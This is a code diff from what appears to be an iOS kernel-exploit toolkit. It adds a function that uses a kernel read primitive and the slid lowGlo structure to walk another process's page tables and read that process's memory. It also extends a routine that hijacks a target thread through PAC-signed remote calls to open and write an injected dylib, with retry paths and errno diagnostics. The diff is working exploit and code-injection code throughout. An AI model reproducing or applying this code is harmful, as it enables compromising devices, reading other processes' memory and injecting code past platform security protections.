@@ -9941,6 +9941,89 @@ static BOOL RCDuoRemoteSpill(
     return YES;
 }
 
+static BOOL RCDuoReadTargetMemoryViaAperture(
+    uint64_t targetProc, uint64_t va, void *out, size_t size,
+    krw_log_block_t logger, NSError **error) {
+    if (!targetProc || !out || !size || size > 0x100) return NO;
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    uint64_t lowGlo = UINT64_C(0xfffffff00b2e0000) +
+        krw_info().kernelSlide;
+    const uint64_t pageMask = UINT64_C(0x3fff);
+    const uint64_t tableMask = UINT64_C(0x0000ffffffffc000);
+    uint64_t magic = 0, firstPhys = 0, physMapBase = 0, physMapEnd = 0;
+    uint64_t rawRo = 0, rawTask = 0, rawMap = 0, rawPmap = 0, rawRoot = 0;
+    uint64_t apertureOffset = 0, tableVA = 0, entry = 0;
+    uint64_t pageAlias = 0;
+    if ((va & pageMask) + size > 0x4000) return NO;
+    if (!RCReadSessionBegin(error, @"aperture target memory")) return NO;
+    BOOL ok =
+        RCRead64(lowGlo + 0x80, &magic, error, @"aperture lowGlo magic") &&
+        RCRead64(lowGlo + 0xd0, &firstPhys, error, @"aperture first phys") &&
+        RCRead64(lowGlo + 0xe0, &physMapBase, error, @"aperture base") &&
+        RCRead64(lowGlo + 0xe8, &physMapEnd, error, @"aperture end") &&
+        RCRead64(targetProc + o->proc_ro, &rawRo, error, @"aperture proc_ro");
+    if (ok && (magic != UINT64_C(0xC0DEC0DE) || !firstPhys ||
+               !physMapBase || physMapEnd <= physMapBase ||
+               firstPhys >= physMapBase)) ok = NO;
+    uint64_t ro = RCPointerForAccess(rawRo);
+    if (ok) ok = RCIsKernelPointer(ro) &&
+        RCRead64(ro + 0x8, &rawTask, error, @"aperture pr_task");
+    uint64_t task = RCPointerForAccess(rawTask);
+    if (ok) ok = RCIsKernelPointer(task) &&
+        RCRead64(task + o->task_map, &rawMap, error, @"aperture task map");
+    uint64_t map = RCPointerForAccess(rawMap);
+    if (ok) ok = RCIsKernelPointer(map) &&
+        RCRead64(map + o->vm_map_pmap, &rawPmap, error, @"aperture map pmap");
+    uint64_t pmap = RCPointerForAccess(rawPmap);
+    if (ok) ok = RCIsKernelPointer(pmap) &&
+        RCRead64(pmap + o->pmap_tte, &rawRoot, error, @"aperture root");
+    uint64_t rootTableVA = RCPointerForAccess(rawRoot);
+    if (ok && !RCIsKernelPointer(rootTableVA)) ok = NO;
+    if (ok) {
+        apertureOffset = physMapBase - firstPhys;
+        const unsigned shifts[3] = {36, 25, 14};
+        tableVA = rootTableVA;
+        for (unsigned level = 0; level < 3 && ok; ++level) {
+            uint64_t index = (va >> shifts[level]) & 0x7ff;
+            ok = RCRead64(tableVA + index * 8, &entry, error,
+                          @"aperture page-table entry");
+            if (!ok) break;
+            if ((entry & 3) != 3) { ok = NO; break; }
+            if (level < 2) {
+                uint64_t childPA = entry & tableMask;
+                tableVA = childPA + apertureOffset;
+                if (!childPA || tableVA < physMapBase ||
+                    tableVA >= physMapEnd) { ok = NO; break; }
+            } else {
+                uint64_t pagePA = entry & tableMask;
+                pageAlias = pagePA + apertureOffset + (va & pageMask);
+                if (!pagePA || pageAlias < physMapBase ||
+                    pageAlias >= physMapEnd) { ok = NO; break; }
+            }
+        }
+    }
+    if (ok) {
+        uint8_t *dst = out;
+        size_t done = 0;
+        while (done < size && ok) {
+            uint64_t qword = 0;
+            size_t chunk = size - done;
+            if (chunk > 8) chunk = 8;
+            ok = RCRead64(pageAlias + done, &qword, error,
+                          @"aperture alias read");
+            if (ok) memcpy(dst + done, &qword, chunk);
+            done += chunk;
+        }
+    }
+    NSError *endError = nil;
+    BOOL ended = RCReadSessionEnd(&endError, @"aperture target memory");
+    if (!ok && !endError && error && *error == nil) {
+        *error = RCError(240, @"target memory aperture read failed");
+    }
+    (void)logger;
+    return ok && ended;
+}
+
 static BOOL RCDuoInjectDylibBody(
     RCDuoPACSigner *signer, uint64_t targetThread,
     uint64_t targetOriginalOptions, mach_port_t exceptionPort,
@@ -9968,7 +10051,9 @@ static BOOL RCDuoInjectDylibBody(
     uint64_t dlerrorFn = 0, strlenFn = 0;
     uint64_t scratch = 0, pathBuffer = 0, remoteBuffer = 0;
     uint64_t envResult = 0, callResult = 0, handle = 0;
-    uint64_t envLength = 0;
+    uint64_t envLength = 0, targetErrnoPointer = 0;
+    uint32_t targetErrno = 0;
+    char shownPath[65] = {0};
     uint64_t basePointer = 0, suffixAddress = 0;
     const char *envSource = "TMPDIR";
     size_t received = 0, written = 0;
@@ -10009,8 +10094,10 @@ static BOOL RCDuoInjectDylibBody(
     memcpy(table + 0x10, "TMPDIR", 7);
     const char *tmpSuffix = "/mirsa_live_edit.dylib";
     const char *homeSuffix = "/tmp/mirsa_live_edit.dylib";
+    const char *altSuffix = "/mr2.dylib";
     memcpy(table + 0x20, tmpSuffix, strlen(tmpSuffix) + 1);
     memcpy(table + 0x40, homeSuffix, strlen(homeSuffix) + 1);
+    memcpy(table + 0x50, altSuffix, strlen(altSuffix) + 1);
     table[0x70] = 16;   /* sockaddr_in.sin_len */
     table[0x71] = 2;    /* AF_INET */
     table[0x72] = (uint8_t)(payloadPort >> 8);
@@ -10097,6 +10184,31 @@ static BOOL RCDuoInjectDylibBody(
             &operationError, @"inject-open-dylib")) goto cleanup;
     fileFd = (int32_t)(uint32_t)callResult;
     if (fileFd < 0) {
+        /* Capture the target errno and actual path before retrying. */
+        uint64_t errnoFn = 0;
+        if (RCDuoResolveRemoteSymbol("__error", &errnoFn, NULL) &&
+            RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, errnoFn,
+                0, 0, 0, 0, &targetErrnoPointer, logger, NULL,
+                @"diag-errno-ptr")) {
+            targetErrnoPointer &= kDuoUserVAMask;
+            targetErrno = 0;
+            if (targetErrnoPointer &&
+                RCDuoReadTargetMemoryViaAperture(targetProc,
+                    targetErrnoPointer, &targetErrno,
+                    sizeof(targetErrno), logger, NULL)) {
+                RCLog(logger,
+                      @"RC DUO INJECT open_errno target_pid=%d errno=%u",
+                      targetPID, targetErrno);
+            }
+        }
+        memset(shownPath, 0, sizeof(shownPath));
+        if (RCDuoReadTargetMemoryViaAperture(targetProc, pathBuffer,
+                shownPath, sizeof(shownPath) - 1, logger, NULL)) {
+            RCLog(logger,
+                  @"RC DUO INJECT open_path target_pid=%d path=%s",
+                  targetPID, shownPath);
+        }
         /* Fall back to HOME/tmp/... when TMPDIR is empty or unusable. */
         RCLog(logger,
               @"RC DUO INJECT open_retry source=%s first_fd=%d target_pid=%d",
@@ -10129,9 +10241,66 @@ static BOOL RCDuoInjectDylibBody(
             if (fileFd >= 0) envSource = "HOME";
         }
         if (fileFd < 0) {
+            /* Try a fresh short filename in TMPDIR to rule out a stale
+             * existing file left by an earlier attempt. */
+            uint64_t tmpResult = 0, tmpPointer = 0;
+            if (RCDuoCallRemote(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending,
+                    pendingActive, getenvFn, scratch + 0x10, 0, 0, 0,
+                    &tmpResult, logger, &operationError,
+                    @"inject-getenv-alt") &&
+                (tmpPointer = tmpResult & kDuoUserVAMask)) {
+                if (RCDuoCallRemote(signer, targetThread,
+                        targetOriginalOptions, exceptionPort, pending,
+                        pendingActive, strcpyFn, pathBuffer, tmpPointer,
+                        0, 0, &callResult, logger, &operationError,
+                        @"inject-strcpy-alt") &&
+                    RCDuoCallRemote(signer, targetThread,
+                        targetOriginalOptions, exceptionPort, pending,
+                        pendingActive, strcatFn, pathBuffer,
+                        scratch + 0x50, 0, 0, &callResult, logger,
+                        &operationError, @"inject-strcat-alt") &&
+                    RCDuoCallRemote(signer, targetThread,
+                        targetOriginalOptions, exceptionPort, pending,
+                        pendingActive, openFn, pathBuffer, 0x601, 0644,
+                        0, &callResult, logger, &operationError,
+                        @"inject-open-dylib-alt")) {
+                    fileFd = (int32_t)(uint32_t)callResult;
+                    if (fileFd >= 0) envSource = "TMPDIR-alt";
+                }
+            }
+        }
+        if (fileFd < 0) {
+            /* Capture final errno/path for the report. */
+            uint64_t errnoFn = 0;
+            if (RCDuoResolveRemoteSymbol("__error", &errnoFn, NULL) &&
+                RCDuoCallRemote(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending,
+                    pendingActive, errnoFn, 0, 0, 0, 0,
+                    &targetErrnoPointer, logger, NULL,
+                    @"diag-errno-final")) {
+                targetErrnoPointer &= kDuoUserVAMask;
+                targetErrno = 0;
+                if (targetErrnoPointer &&
+                    RCDuoReadTargetMemoryViaAperture(targetProc,
+                        targetErrnoPointer, &targetErrno,
+                        sizeof(targetErrno), logger, NULL)) {
+                    RCLog(logger,
+                          @"RC DUO INJECT open_errno_final target_pid=%d errno=%u",
+                          targetPID, targetErrno);
+                }
+            }
+            memset(shownPath, 0, sizeof(shownPath));
+            if (RCDuoReadTargetMemoryViaAperture(targetProc, pathBuffer,
+                    shownPath, sizeof(shownPath) - 1, logger, NULL)) {
+                RCLog(logger,
+                      @"RC DUO INJECT open_path_final target_pid=%d path=%s",
+                      targetPID, shownPath);
+            }
             operationError = RCError(217, [NSString stringWithFormat:
-                @"target open failed fd=%d path_source=%s env_length=%llu",
-                fileFd, envSource, (unsigned long long)envLength]);
+                @"target open failed fd=%d path_source=%s env_length=%llu errno=%u path=%s",
+                fileFd, envSource, (unsigned long long)envLength,
+                targetErrno, shownPath]);
             goto cleanup;
         }
     }
